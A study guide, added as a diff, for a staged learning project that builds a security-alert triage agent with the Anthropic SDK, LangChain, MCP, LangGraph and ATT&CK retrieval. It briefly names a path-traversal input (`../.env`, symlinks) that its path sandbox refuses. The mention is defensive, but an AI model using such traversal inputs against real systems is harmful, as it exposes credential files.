@@ -1,0 +1,647 @@
+# agents-lab study guide
+
+A detailed guide to this whole project, kept up to date by Claude Code with every change (rules in CLAUDE.md). Read top to bottom for the big picture, or jump to a component.
+
+> NOTE: Sections 1–4 and 6 were filled from the code as of commit `e811e45` plus the uncommitted `05-multi-agent/agent.py`. Doc links point to the LangChain/LangGraph 1.x docs at docs.langchain.com and were not checked one by one: if a link 404s, search the page title there.
+
+## 1. Big picture
+
+- **What it does:** A security-alert triage assistant, built up one layer per week of the learning plan. The domain is fixed throughout: one sample auth/nginx log (`sample.log`), a small threat-intel file (`ip_intel.json`) and a three-rule SSH runbook (`runbook.md`). Week 1 investigates that log with a hand-written tool loop against the Anthropic SDK. Week 2 rebuilds it with LangChain's `create_agent` plus middleware (human approval, retries, summarization). Week 3 moves the log/IP tools into **ops-mcp**, a FastMCP server, and loads them into an agent over stdio via `langchain-mcp-adapters`. Week 4 replaces the free-form agent with an explicit **LangGraph triage graph**: classify the alert → investigate (fixed tool calls for SSH, a nested `create_agent` for web, nothing for benign) → assess against the runbook with structured output → validate the IPs in code → pause for human approval → block → report. State is checkpointed in Postgres, so threads can be inspected (`history.py`) and forked (`fork.py`). Week 5 (in progress) adds **agentic RAG**: MITRE ATT&CK techniques embedded locally into an in-memory vector store and exposed as a `search_mitre_attack` tool that an agent calls on demand. The planned supervisor with researcher and writer subagents doesn't exist yet.
+- **How to run it:** `uv run langgraph dev` (Studio), `npx @modelcontextprotocol/inspector` (MCP). Postgres checkpointer via `POSTGRES_URI`; tracing in LangSmith. Per component, from the repo root:
+  - `uv run python 00-setup/check_env.py`: packages, keys, one traced model call
+  - `uv run python 01-raw-loop/agent.py "question"` / `02-create-agent/agent.py` / `03-MCP/agent.py`
+  - `uv run python 04-langgraph/triage.py`: runs the 3 sample alerts, each in its own thread, and prompts for approval
+  - `uv run python 04-langgraph/history.py <thread_id>` and `fork.py <thread_id> <step> <as_node> '<json>'`
+  - `uv run python 05-multi-agent/attack.py`: builds or loads the ATT&CK index and checks retrieval quality. `tools.py` and `embeddings.py` self-test the same way. `agent.py` runs the RAG agent (`agent.py --selfcheck` tests only the grounding check)
+- **Tech stack:** Python 3.13, uv (workspace, `uv run`). Locked versions from `uv.lock`: langchain 1.5.2, langchain-core 1.8.4, langgraph 1.2.24, langchain-anthropic 1.7.12, langchain-mcp-adapters 0.3.2, langgraph-checkpoint-postgres 3.2.1, fastmcp 3.4.12, fastembed 0.10.0, langsmith 0.16.2, anthropic 2.14.0, langgraph-cli 0.4.43 (dev). Model: `MODEL` from `.env`, default `claude-sonnet-5-5`. Postgres 18 in WSL for checkpoints. Embeddings: `BAAI/bge-small-en-v1.5` (384-dim, ONNX on CPU).
+
+```mermaid
+flowchart LR
+    %% Architecture: components and what calls what
+    User([User / CLI]) --> Raw[01 raw loop<br/>Anthropic SDK]
+    User --> CA[02 create_agent<br/>+ middleware]
+    User --> MA[03 agent<br/>MCP tools]
+    User --> Graph[04 triage graph]
+    Studio([LangGraph Studio<br/>langgraph dev]) -->|studio_graph| Graph
+    User --> RAG[05 RAG agent]
+
+    MA -->|stdio| MCP[ops-mcp server<br/>03-MCP/server.py]
+    Graph -->|stdio, one session| MCP
+    RAG -->|stdio| MCP
+    Graph --> WebAgent[web agent<br/>nested create_agent]
+    WebAgent --> MCP
+    Graph --> PG[(Postgres<br/>AsyncPostgresSaver)]
+    Graph -->|act| BL[03-MCP/data/blocklist.txt]
+    MCP --> Data[03-MCP/data<br/>sample.log, ip_intel.json, runbook.md]
+    Graph -->|assess reads| Data
+
+    RAG --> Search[search_mitre_attack tool]
+    Search --> VS[(InMemoryVectorStore<br/>attack-index-20.1.json)]
+    VS --> Emb[FastEmbed<br/>bge-small]
+
+    Raw & CA & MA & Graph & RAG -.traces.-> LS[(LangSmith)]
+```
+
+## 2. Concepts index
+
+| Concept | What it is (one line) | Where in the code | Docs |
+| --- | --- | --- | --- |
+| Agent loop | Call the model, run the tools it asks for, send results back, repeat until no tool call | `01-raw-loop/agent.py:195-239` | [Anthropic tool use](https://docs.claude.com/en/docs/agents-and-tools/tool-use/overview) |
+| Tool schema = prompt | The model sees only name, description and JSON schema, so the description is the instruction | `01-raw-loop/agent.py:122-190`, `05-multi-agent/tools.py:11-22` | [Tools](https://docs.langchain.com/oss/python/langchain/tools) |
+| Forced tool choice | `tool_choice={"type":"tool",...}` makes the model call one specific tool | `01-raw-loop/agent.py:201-204` | [Anthropic tool use](https://docs.claude.com/en/docs/agents-and-tools/tool-use/implement-tool-use) |
+| Tool errors as results | Exceptions go back as `is_error` tool results so the model can recover | `01-raw-loop/agent.py:229-236` | [Anthropic tool use](https://docs.claude.com/en/docs/agents-and-tools/tool-use/implement-tool-use) |
+| Path sandboxing | `_safe()` resolves paths and refuses anything outside `data/` | `03-MCP/server.py:23-28` | — |
+| Tracing | `wrap_anthropic` / `@traceable` / env vars send every call to LangSmith | `01-raw-loop/agent.py:28-29,47`; `.env.example` | [LangSmith observability](https://docs.langchain.com/langsmith/observability-quickstart) |
+| `init_chat_model` | Provider-agnostic chat model factory from a model string | `04-langgraph/triage.py:32`, `00-setup/check_env.py:36` | [Models](https://docs.langchain.com/oss/python/langchain/models) |
+| `@tool` | Turns a typed, docstringed function into a LangChain tool | `02-create-agent/agent.py:46-84` | [Tools](https://docs.langchain.com/oss/python/langchain/tools) |
+| `create_agent` | LangChain 1.x prebuilt agent: a LangGraph graph with model and tools nodes | `02-create-agent/agent.py:86-108`, `04-langgraph/triage.py:100-109`, `05-multi-agent/agent.py:78` | [Agents](https://docs.langchain.com/oss/python/langchain/agents) |
+| Middleware | Hooks around the model and tool calls inside `create_agent` | `02-create-agent/agent.py:90-106` | [Middleware](https://docs.langchain.com/oss/python/langchain/middleware) |
+| HumanInTheLoopMiddleware | Interrupts before chosen tool calls; resume with approve/edit/reject decisions | `02-create-agent/agent.py:91-94,117-129` | [Human-in-the-loop](https://docs.langchain.com/oss/python/langchain/human-in-the-loop) |
+| ToolRetryMiddleware | Retries failing calls to named tools | `02-create-agent/agent.py:95-99` | [Middleware](https://docs.langchain.com/oss/python/langchain/middleware) |
+| SummarizationMiddleware | Compresses old messages once a message/token threshold is hit | `02-create-agent/agent.py:100-104` | [Short-term memory](https://docs.langchain.com/oss/python/langchain/short-term-memory) |
+| MCP server | Process that exposes tools/resources/prompts over the Model Context Protocol | `03-MCP/server.py` | [MCP architecture](https://modelcontextprotocol.io/docs/learn/architecture), [FastMCP](https://gofastmcp.com) |
+| MCP resource | Read-only data addressed by URI (`docs://runbook`), not a callable action | `03-MCP/server.py:18-21` | [MCP resources](https://modelcontextprotocol.io/docs/learn/server-concepts) |
+| stdio transport | Client spawns the server as a subprocess and talks JSON-RPC over stdin/stdout | `03-MCP/server.py:71-72`, `04-langgraph/triage.py:278-284` | [MCP transports](https://modelcontextprotocol.io/docs/learn/architecture) |
+| `MultiServerMCPClient` / `load_mcp_tools` | Convert MCP tools into LangChain tools; `.session()` keeps one server process open | `03-MCP/agent.py:65-73`, `04-langgraph/triage.py:331-342` | [MCP in LangChain](https://docs.langchain.com/oss/python/langchain/mcp) |
+| `StateGraph` + TypedDict state | Graph whose nodes read the shared state and return partial updates | `04-langgraph/triage.py:56-66,247-276` | [Graph API](https://docs.langchain.com/oss/python/langgraph/graph-api) |
+| Reducers | `Annotated[list, operator.add]` merges updates by appending instead of replacing | `04-langgraph/triage.py:59,62` | [Graph API: reducers](https://docs.langchain.com/oss/python/langgraph/graph-api#reducers) |
+| Conditional edges | A function of the state picks the next node | `04-langgraph/triage.py:258-263,210-214,272` | [Graph API: edges](https://docs.langchain.com/oss/python/langgraph/graph-api#conditional-edges) |
+| `Command` (goto + update) | A node returns its state update and the next node together | `04-langgraph/triage.py:137-150` | [Graph API: Command](https://docs.langchain.com/oss/python/langgraph/graph-api#command) |
+| Structured output | `with_structured_output(PydanticModel)` makes the model return validated fields | `04-langgraph/triage.py:42-54` | [Structured output](https://docs.langchain.com/oss/python/langchain/structured-output) |
+| Deterministic guardrail node | Plain code checks LLM output (valid IP, seen in evidence, not internal) | `04-langgraph/triage.py:114-136` | — |
+| Agent as a node (subgraph) | A `create_agent` graph invoked inside a node; it shows up as a subgraph in streams | `04-langgraph/triage.py:184-186` | [Subgraphs](https://docs.langchain.com/oss/python/langgraph/use-subgraphs) |
+| `interrupt()` | Pauses the graph inside a node; `Command(resume=...)` restarts that node with the value | `04-langgraph/triage.py:140-145,354` | [Interrupts](https://docs.langchain.com/oss/python/langgraph/interrupts) |
+| Checkpointer | Saves state after every step, keyed by `thread_id` (InMemorySaver → AsyncPostgresSaver) | `02-create-agent/agent.py:107`, `04-langgraph/triage.py:336-342` | [Persistence](https://docs.langchain.com/oss/python/langgraph/persistence) |
+| Threads | `config={"configurable": {"thread_id": ...}}` selects which saved conversation/run to continue | `04-langgraph/triage.py:345-348` | [Persistence: threads](https://docs.langchain.com/oss/python/langgraph/persistence#threads) |
+| Idempotent side effects | `block_ip` does nothing if the IP is already listed, because nodes re-run on resume/fork | `04-langgraph/triage.py:68-80` | [Durable execution](https://docs.langchain.com/oss/python/langgraph/durable-execution) |
+| Streaming modes | `updates`, `custom` (`get_stream_writer`), `messages` (tokens), `subgraphs=True` | `04-langgraph/triage.py:168-177,294-329` | [Streaming](https://docs.langchain.com/oss/python/langgraph/streaming) |
+| State history | `aget_state_history` lists every checkpoint of a thread, newest first | `04-langgraph/history.py:25-37` | [Time travel](https://docs.langchain.com/oss/python/langgraph/use-time-travel) |
+| Time travel / fork | `aupdate_state(old_config, values, as_node=...)` makes a branch; `ainvoke(None, cfg)` continues it | `04-langgraph/fork.py:28-40` | [Time travel](https://docs.langchain.com/oss/python/langgraph/use-time-travel) |
+| `langgraph.json` + Studio | Registers graphs for `langgraph dev`; the server supplies its own checkpointer | `langgraph.json`, `04-langgraph/triage.py:287-292` | [Studio](https://docs.langchain.com/langsmith/studio), [CLI config](https://docs.langchain.com/langsmith/cli) |
+| Embeddings | Text → vector; queries and documents can be embedded differently | `05-multi-agent/embeddings.py:9-21` | [Embeddings](https://docs.langchain.com/oss/python/integrations/text_embedding), [FastEmbed](https://qdrant.github.io/fastembed/) |
+| Vector store | Stores (vector, Document) pairs; similarity search with scores | `05-multi-agent/attack.py:61-67` | [Vector stores](https://docs.langchain.com/oss/python/integrations/vectorstores) |
+| Agentic RAG | Retrieval exposed as a tool; the agent decides when and what to search | `05-multi-agent/tools.py:9-34`, `05-multi-agent/agent.py:74-80` | [Retrieval](https://docs.langchain.com/oss/python/langchain/retrieval) |
+| Score threshold | Drop weak hits so the tool can say "no match" instead of returning noise | `05-multi-agent/tools.py:6,23-25` | [Retrieval](https://docs.langchain.com/oss/python/langchain/retrieval) |
+| Grounding check | Compare cited IDs/links in the answer with what retrieval actually returned | `05-multi-agent/agent.py:44-53` | [Evaluation](https://docs.langchain.com/langsmith/evaluation) |
+
+## 3. Walkthrough by component
+
+_One subsection per component, in the order the plan built them. Each covers: purpose; key code (short excerpts with file and line range); why it's built this way; alternatives; gotchas._
+
+### 3.1 Setup (`00-setup/`)
+
+**Purpose.** Smoke test before any agent work: the packages import, the keys are present, and one model call shows up as a trace in LangSmith.
+
+**Key code.** `00-setup/check_env.py:33-38`
+```python
+from langchain.chat_models import init_chat_model
+model = init_chat_model(os.getenv("MODEL", "claude-sonnet-5-5"), model_provider="anthropic")
+reply = model.invoke("Reply with exactly: setup works")
+```
+
+**Why this way.** Tracing in LangSmith needs no code: with `LANGSMITH_TRACING=true` and `LANGSMITH_API_KEY` in the environment, every LangChain call is traced automatically. The script reports only whether each key is *present*, never its value.
+
+**Alternatives.** `langsmith`'s own client could check the API key directly. One model call does the same check end to end.
+
+**Gotchas.** `load_dotenv()` with no argument searches up from the *current working directory*, so run from the repo root. Copy `.env.example` → `.env`; `LANGSMITH_PROJECT` picks the project the traces land in.
+
+### 3.2 Raw agent loop (`01-raw-loop/`)
+
+**Purpose.** Shows that an "agent" is just a loop: no framework, only the Anthropic SDK and hand-written JSON tool schemas.
+
+**Key code.** The loop, `01-raw-loop/agent.py:200-237` (condensed):
+```python
+for step in range(1, MAX_STEPS + 1):
+    tool_choice = {"type": "tool", "name": "submit_report"} if step == MAX_STEPS else {"type": "auto"}
+    resp = client.messages.create(model=MODEL, system=SYSTEM, tools=TOOLS, messages=messages, tool_choice=tool_choice)
+    messages.append({"role": "assistant", "content": resp.content})
+    if resp.stop_reason != "tool_use":
+        return text_of(resp)
+    results = [{"type": "tool_result", "tool_use_id": b.id, "content": run(b), "is_error": ...} for b in tool_use_blocks]
+    messages.append({"role": "user", "content": results})
+```
+- Tool results go back in a **user** message, matched to each call by `tool_use_id`.
+- `stop_reason == "tool_use"` is the only signal that the model wants to keep going.
+- `MAX_STEPS` puts a hard limit on the loop. On the last step the forced `tool_choice` makes the model produce a report instead of stopping silently.
+- `submit_report` is a "final answer as a tool": it gives you structured output without a structured-output API.
+- `_safe()` (`:39-44`) resolves the path *before* checking it, so `../.env` and symlinks can't escape `data/`.
+- `wrap_anthropic(...)` plus `@traceable(run_type="tool")` produce a LangSmith trace with model spans and tool spans.
+
+**Why this way.** It shows everything the frameworks later hide: message bookkeeping, tool dispatch, error handling, step limits and token accounting (`total_in`/`total_out`).
+
+**Alternatives.** The rest of the repo: `create_agent` (3.3) and an explicit graph (3.5).
+
+**Gotchas.**
+> NOTE: Known bugs in this file, left in as a record of what was learned:
+> - `client.messages.create` is called **twice** per step (`:206-212`). The second call drops the forced `tool_choice` and doubles the cost.
+> - `:226` reads `is_error` before it's assigned, so the first `submit_report` raises `UnboundLocalError`.
+> - `lookup_failed_attempts_by_ip` (`:99`) runs `"\n".join(...)` on a single string, which puts a newline between every character. The fixed version is in `03-MCP/server.py:68`.
+> - That tool's description is `"IP tool"` (`:158`). This was deliberate, to see how a vague description affects tool choice.
+
+### 3.3 create_agent (`02-create-agent/`)
+
+**Purpose.** Rebuilds Week 1 with LangChain 1.x, in about a third of the code, and adds a `block_ip` tool that waits for human approval before it runs.
+
+**Key code.** `02-create-agent/agent.py:86-108`
+```python
+agent = create_agent(
+    model=os.getenv("MODEL"),
+    tools=[block_ip, read_file, grep_log, lookup_ip, check_env_file],
+    system_prompt=SYSTEM,
+    middleware=[
+        HumanInTheLoopMiddleware(interrupt_on={"block_ip": {"allowed_decisions": ["approve", "edit", "reject"]}, ...}),
+        ToolRetryMiddleware(max_retries=2, tools=["lookup_ip"], on_failure="continue"),
+        SummarizationMiddleware(MODEL, trigger=[("messages", 10), ("tokens", 2000)], keep=("messages", 4)),
+    ],
+    checkpointer=InMemorySaver(),
+)
+```
+Resume loop, `:114-129`:
+```python
+result = agent.invoke({"messages": [...]}, config=config, version="v2")
+while result.interrupts:
+    for req in result.interrupts[0].value["action_requests"]: ...   # one per pending tool call
+    result = agent.invoke(Command(resume={"decisions": decisions}), config=config, version="v2")
+```
+- `@tool` builds the schema from type hints and the docstring, replacing the hand-written `TOOLS` list.
+- `create_agent` returns a compiled LangGraph graph with a `model` node and a `tools` node. Middleware hooks in around those nodes.
+- HITL **needs a checkpointer**: an interrupt saves state and ends the call, and the resume picks up the same `thread_id`.
+- `version="v2"` returns a result object with `.interrupts` and `.value` instead of a plain dict.
+
+**Why this way.** Middleware is the 1.x extension point. Approval, retry and context compaction are options you configure, not branches you write into the loop.
+
+**Alternatives.** `create_react_agent` and `AgentExecutor` are deprecated (see CLAUDE.md). An `interrupt()` written inside your own tool gives finer control, and Week 4 does that.
+
+**Gotchas.**
+- Summarizing at 2,000 tokens is very aggressive. It was set low to watch summarization happen.
+> NOTE: Known issues:
+> - `interrupt_on` names `count_by_ip`, a tool that doesn't exist.
+> - The `edit` branch (`:126-127`) is `...`, so it adds no decision. A resume then has fewer decisions than action requests, and the middleware rejects it.
+> - `model=os.getenv("MODEL")` has no default.
+> - `client = wrap_anthropic(...)` is never used.
+> - `02-create-agent/data/` is also a uv workspace member, with its own `pyproject.toml` that depends on `deepagents`, and it has Windows `:Zone.Identifier` files. This looks accidental.
+
+### 3.4 ops-mcp server (`03-MCP/`)
+
+**Purpose.** Moves the tools out of the agent into a standalone **MCP server**, so that any MCP client can use them: Claude Code, MCP Inspector, the LangChain agents in Weeks 3–5.
+
+**Key code.** Server, `03-MCP/server.py:13-21,30-36,71-72`:
+```python
+mcp = FastMCP(name="MyServer", instructions="This MCP server provides security analysis tools.")
+
+@mcp.resource("docs://runbook", mime_type="text/markdown")
+def runbook() -> str: ...
+
+@mcp.tool
+def grep_log(pattern: str, file: str = "sample.log", max_lines: int = 50) -> str: ...
+
+if __name__ == "__main__":
+    mcp.run(transport="stdio")
+```
+Tools: `grep_log`, `read_file`, `lookup_ip`, `lookup_failed_attempts_by_ip`.
+
+Client, `03-MCP/agent.py:65-76`:
+```python
+client = MultiServerMCPClient({"ops": {"transport": "stdio", "command": sys.executable,
+                                       "args": [str(Path(__file__).parent / "server.py")]}})
+tools = await client.get_tools()
+agent = build_agent(tools)          # block_ip stays local: [block_ip, *mcp_tools]
+```
+- **Tools vs resources:** a tool is something the *model* decides to call. A resource is data the *client application* reads. `create_agent` turns only the tools into LangChain tools; the runbook resource is left for the client to fetch.
+- `instructions=` reaches the client at initialization, and Claude Code adds it to its system prompt.
+- `command: sys.executable` starts the server in the same venv as the client, so its imports work.
+- `block_ip` stays a **local** tool because it has a side effect and needs approval, and the approval lives in the agent's middleware.
+
+**Why this way.** It's the MCP pattern: write a tool once and reuse it in every host. Weeks 4 and 5 import this same server.
+
+**Alternatives.** Streamable HTTP transport (`mcp.run(transport="http")`) for a long-running shared server. stdio suits one client that spawns the server locally.
+
+**Gotchas.**
+- `client.get_tools()` with no session opens a **new server process for every tool call**. That's fine for a demo, but Week 4 uses `client.session("ops")` + `load_mcp_tools(session)` to keep one process open.
+- MCP tools are async-only, so the agent must use `ainvoke`/`astream`.
+- The blocklist file `03-MCP/data/blocklist.txt` is gitignored.
+- Debug with `npx @modelcontextprotocol/inspector`, pointing it at `uv run python 03-MCP/server.py`.
+
+### 3.5 Triage graph (`04-langgraph/triage.py`, `langgraph.json`)
+
+**Purpose.** Replaces "let the agent decide everything" with an explicit workflow. The graph controls the flow; LLMs make only the narrow judgments (classify, assess, the web investigation); plain code validates their output before anything has a side effect.
+
+```mermaid
+flowchart TD
+    S([START]) --> C[classify<br/>LLM, structured]
+    C -->|ssh| SSH[ssh_investigate<br/>fixed MCP calls]
+    C -->|web| WEB[web_investigate<br/>nested create_agent]
+    C -->|benign| B[benign]
+    SSH --> A[assess<br/>LLM + runbook, structured]
+    WEB --> A
+    B --> A
+    A --> CK[check_ips<br/>plain code]
+    CK -->|HIGH and IPs| AP[approve<br/>interrupt]
+    CK -->|otherwise| R[report]
+    AP -->|Command goto act| ACT[act<br/>block_ip]
+    AP -->|Command goto report| R
+    ACT --> R
+    R --> E([END])
+```
+
+**Key code.**
+
+State, `04-langgraph/triage.py:56-66`:
+```python
+class Alerts(TypedDict):
+    alert: str
+    alert_type: Literal["ssh", "web", "benign"]
+    findings: Annotated[list[str], operator.add]   # reducer: updates append
+    severity: Literal["LOW", "MEDIUM", "HIGH"]
+    ips_to_block: list[str]                        # no reducer: updates replace
+    actions: Annotated[list[str], operator.add]
+    ...
+```
+Nodes return only the keys they change, e.g. `{"alert_type": "ssh"}`. A key with a reducer is merged (`old + new`); a key without one is overwritten. That's why `check_ips` can *replace* `ips_to_block` with the filtered list, while `approve` and `act` both *add* to `actions`.
+
+Structured output, `:42-54`:
+```python
+class Assessment(BaseModel):
+    severity: Literal["LOW", "MEDIUM", "HIGH"]
+    ips_to_block: list[IPBlock]      # each with ip + reason
+    reason: str
+assessor = model.with_structured_output(Assessment, method="json_schema")
+```
+`Literal` types become enums in the JSON schema, so the router can rely on exact strings.
+
+Three kinds of investigation node:
+- `ssh_investigate` (`:167-182`) is **deterministic**: it calls MCP tools directly in a fixed order, `await by_name[name].ainvoke(args)`, with no LLM. Use this when you already know the steps.
+- `web_investigate` (`:184-186`) runs a **nested agent** (`build_web_agent`, `:100-109`) restricted to three tools. Use this when the steps depend on what turns up.
+- `benign` (`:111-112`) is a stub that adds one finding.
+
+Guardrail, `check_ips` (`:114-136`): drops any IP the assessor proposed that isn't a valid address, **doesn't appear in the findings text**, is in RFC 1918 space, or isn't IPv4. The LLM proposes; code decides what's allowed.
+
+Approval with `interrupt` + `Command`, `:137-150`:
+```python
+def approve(state) -> Command[Literal["act", "report"]]:
+    answer = interrupt({"question": ..., "ips": ips, "reason": ..., "options": ["approve", "reject"]})
+    if answer == "approve":
+        return Command(goto="act", update={"actions": [f"Approved to block IPs: ..."]})
+    return Command(goto="report", update={"actions": [f"Rejected blocking IPs: ..."]})
+```
+The `Command[Literal[...]]` return annotation is how LangGraph (and Studio's drawing) knows which edges this node can take: there's no `add_edge` from `approve`. Anything other than an exact `"approve"` counts as a rejection, so it **fails closed**.
+
+Wiring, `:247-276`: `add_node`, `add_edge(START, "classify")`, `add_conditional_edges("classify", lambda s: s["alert_type"], {...})`, `add_conditional_edges("check_ips", pick_next)`, `compile(checkpointer=...)`.
+
+Running it, `main()` `:331-356`: one MCP session and one `AsyncPostgresSaver` stay open for the whole run. Each alert gets its own `thread_id` (`<run_id>-<index>`). If `stream_run` reports an interrupt, the script asks you and resumes with `Command(resume=answer)` on the same config. At the end it reads the report from `graph.aget_state(config)`.
+
+Streaming, `stream_run` `:294-329`: `stream_mode=["updates","custom","messages"], subgraphs=True` yields `(namespace, mode, chunk)`.
+- `ns == ()` is the outer graph; a non-empty `ns` is the web agent inside `web_investigate`.
+- `custom` carries the progress strings written by `get_stream_writer()` in `ssh_investigate`.
+- `messages` carries LLM tokens. Only the inner agent's prose is printed, because the outer tokens are structured-output JSON.
+- An interrupt arrives as an `__interrupt__` update.
+
+Studio, `langgraph.json` + `studio_graph` (`:287-292`):
+```json
+{"dependencies": ["."], "graphs": {"triage": "./04-langgraph/triage.py:studio_graph"}, "env": ".env"}
+```
+`studio_graph` is an **async context manager factory**: the dev server enters it, and the MCP session stays open for as long as the graph is in use. It passes `checkpointer=None` because the dev server brings its own checkpointer and refuses a graph that has one.
+
+**Why this way.** Routing, the IP checks, the severity gate (`HIGH` *and* IPs) and the approval step are guarantees written in code, not hopes written into a prompt. Each LLM call answers one narrow question with a schema. Postgres keeps state across process restarts, which is what makes `history.py` and `fork.py` possible.
+
+**Alternatives.**
+- One `create_agent` with HITL middleware (Week 3). Less code, but no enforced order of steps.
+- A single LLM-written report instead of the templated `report` node.
+- `Send` for running investigations in parallel.
+- `MemorySaver` for tests, instead of Postgres.
+
+**Gotchas.**
+- **On resume, a node that called `interrupt()` runs again from its first line.** Anything in `approve` before `interrupt()` runs twice. Keep side effects after the interrupt, or in a separate node (`act`).
+- `act` can re-run (replays, forks, retries), so `block_ip` (`:68-80`) is **idempotent**.
+- `await saver.setup()` creates the checkpoint tables. It's safe to run every time.
+- The MCP adapter returns content blocks, hence `result[0]["text"]` in `call()` (`:163-165`).
+- `state.get("block_reasons", {})` covers threads checkpointed before that key was added. Changing the state schema affects threads that are already saved.
+- `assess` reads `runbook.md` straight from disk rather than through the `docs://runbook` MCP resource.
+
+### 3.6 History and forking (`04-langgraph/history.py`, `fork.py`)
+
+**Purpose.** Shows that a checkpointed thread is a **history of snapshots**, not just the latest state: you can list every step and branch from any of them with edited state ("time travel").
+
+**Key code.** `04-langgraph/history.py:25-37`
+```python
+history = [snap async for snap in graph.aget_state_history(config)]   # newest first
+for snap in reversed(history):
+    snap.metadata["step"], snap.metadata["source"], snap.next, snap.values, snap.tasks[*].interrupts
+```
+`04-langgraph/fork.py:29-40`
+```python
+matches = [s async for s in graph.aget_state_history(config) if s.metadata["step"] == step]
+base = matches[-1]                                    # oldest = the original run, not an earlier fork
+fork_config = await graph.aupdate_state(base.config, updates, as_node=as_node)
+result = await graph.ainvoke(None, config=fork_config) # None = continue from this checkpoint
+```
+- Each `StateSnapshot` has `values` (the state), `next` (the nodes still to run), `config` (with `checkpoint_id`), `metadata` (`step`, `source`: `input`/`loop`/`update`/`fork`) and `tasks` (including pending interrupts).
+- `as_node="assess"` makes the update count as `assess`'s output, so the graph continues with whatever follows `assess` (`check_ips`).
+- **Reducers apply to `aupdate_state`**: `findings`/`actions` get appended to, not replaced.
+- The fork is a new branch in the **same thread**; the original checkpoints stay. Example: `fork.py <thread> 3 assess '{"severity": "LOW", "reason": "what-if"}'` replays the decision with a downgraded severity, and the approval step never runs.
+
+**Why this way.** It's the cheapest way to debug an LLM decision: take the real state at the step where it went wrong, change one field, and see what happens next, without paying for or re-running the steps before it. Studio does the same thing in its UI.
+
+**Alternatives.** Studio's "edit state and fork" button. Replaying from a checkpoint *without* edits by passing `checkpoint_id` in the config.
+
+**Gotchas.**
+- Both scripts need live MCP tools just to *build* the graph, because `build_web_agent` looks tools up by name. They use `client.get_tools()` (one process per call), which is fine since they make few tool calls.
+- `from triage import ...` works because `uv run python 04-langgraph/x.py` puts the script's folder on `sys.path`.
+- A fork that reaches `approve` stops at the interrupt again; `fork.py` reports that and exits.
+
+### 3.7 Shared code (`src/`)
+
+**Purpose.** None yet. `src/agents_lab/__init__.py` is the stub `uv init` generated (`main()` prints a greeting), wired up as the `agents-lab` script in `pyproject.toml`. Its only role is to make the repo an installable package, which `langgraph.json`'s `"dependencies": ["."]` relies on.
+
+> NOTE: Shared helpers are still copied between weeks: `_safe`, `MCP_SERVERS`, `block_ip`, the HITL resume loop. They're candidates for `src/agents_lab/` once Week 5 needs them from several files.
+
+### 3.8 Week 5: agentic RAG, memory, supervisor (`05-multi-agent/`)
+
+**Purpose.** Step 1 of Week 5: a retrieval tool over MITRE ATT&CK that an agent calls **on demand**, and a check that the agent's citations really come from retrieval. Not built yet: long-term memory (LangGraph store), supervisor, researcher/writer subagents, retrieval over runbooks and past incidents, approval gate.
+
+**Key code.**
+
+Embeddings, `05-multi-agent/embeddings.py:9-21`:
+```python
+class FastEmbed(Embeddings):
+    def __init__(self, model_name="BAAI/bge-small-en-v1.5"):
+        self._model = TextEmbedding(model_name, cache_dir=str(CACHE_DIR))
+    def embed_documents(self, texts): return [v.tolist() for v in self._model.embed(texts)]
+    def embed_query(self, text):      return next(self._model.query_embed(text)).tolist()
+```
+- Subclassing `langchain_core.embeddings.Embeddings` makes it work with any vector store. The async methods come free from the base class.
+- `query_embed` vs `embed`: BGE adds an instruction prefix to **queries** only. That asymmetry matters for retrieval quality.
+
+Corpus and index, `05-multi-agent/attack.py`:
+- `download_bundle()` (`:25-32`) fetches the STIX bundle for pinned ATT&CK version 20.1, writing to `.part` and then renaming, so a failed download never leaves a truncated file.
+- `technique_docs()` (`:42-58`) makes **one `Document` per technique**, skipping revoked or deprecated ones. `page_content` = `"T1110 Brute Force (tactics: credential-access)\n<cleaned description>"`. `metadata` = `technique_id`, `name`, `tactics`, `url`.
+- `clean()` (`:35-39`) strips `(Citation: ...)`, markdown links and `<code>` tags, which only add noise to the embeddings.
+- `load_attack_store()` (`:61-67`) embeds once (about a minute), then `dump`s vectors and text to `data/attack-index-20.1.json`. Later runs `load` in about a second.
+- The `__main__` block (`:70-83`) is a tiny **retrieval eval**: three behaviour queries, each of which must find its expected technique in the top 3.
+
+The tool, `05-multi-agent/tools.py:9-34`:
+```python
+MIN_SCORE = 0.68
+def make_attack_tool(store) -> BaseTool:
+    @tool
+    def search_mitre_attack(query: str) -> str:
+        """Look up MITRE ATT&CK techniques that match observed attacker behaviour. ...
+          good: "brute force password guessing against SSH accounts"
+          bad:  "sshd Failed password for root from 203.0.113.45" ..."""
+        hits = [(d, s) for d, s in store.similarity_search_with_score(query, k=3) if s >= MIN_SCORE]
+        if not hits:
+            return f"No ATT&CK technique scored above {MIN_SCORE} ... Rephrase as attacker behaviour."
+        return "\n\n".join(f"{id} {name} [tactics] (score)\n{description[:500]}\nSource: {url}" ...)
+```
+- A **factory + closure** binds the store without making it a tool argument the model could see.
+- The docstring is the retrieval prompt. It says *when* to use the tool (to name the technique, not to decide the response), *how* to phrase the query (ATT&CK vocabulary, not raw log lines), and what to do on a miss (rephrase).
+- The **score threshold** turns "the closest 3 vectors, however bad" into an honest "no match", with a hint on how to retry.
+- Each result includes `Source: <url>` so the agent can cite it.
+
+The agent and the grounding check, `05-multi-agent/agent.py`:
+- `main()` (`:74-80`): the ops-mcp tools plus `search_mitre_attack` go into a single `create_agent`, with no checkpointer and no middleware. The system prompt (`:28-31`) asks for ATT&CK IDs with source links and forbids recommending a response for now.
+- `grounding()` (`:44-53`) uses regexes to list technique IDs and URLs in the final report that **never appeared in any `search_mitre_attack` result**. A cited link the tool never returned means the model presented its own memory as a lookup. `--selfcheck` (`:84-95`) unit-tests this with handmade messages.
+- `run()` (`:55-71`) streams with `stream_mode="updates"` and prints each tool call and the first line of its result.
+
+**Why this way.**
+- **Agentic RAG vs a fixed retrieve-then-generate pipeline:** the agent first works out *what happened* with the log/IP tools, then searches with behaviour descriptions. A fixed pipeline would have to search on the raw alert text, which is exactly the "bad" query above.
+- **InMemoryVectorStore + a JSON dump** is enough for about 700 documents, with no service to run.
+- **FastEmbed** runs on CPU via ONNX with no torch; the comment at `embeddings.py:13` explains why langchain-community's wrapper wasn't used.
+- One technique per document means no chunking; each technique is a natural unit of retrieval.
+
+**Alternatives.**
+- pgvector in the Postgres you already run.
+- Chroma or Qdrant.
+- Hybrid BM25 + vector search: technique IDs and names are exact keywords.
+- Chunking long descriptions, using `langchain-text-splitters`, which is installed but unused.
+- A reranker.
+- `sentence-transformers` / `langchain-huggingface`, which are installed but unused for now.
+
+**Gotchas.**
+- `MIN_SCORE = 0.68` was tuned on about six queries; see the `shortcut:` comment at `tools.py:6`. Re-check it against real agent queries in LangSmith.
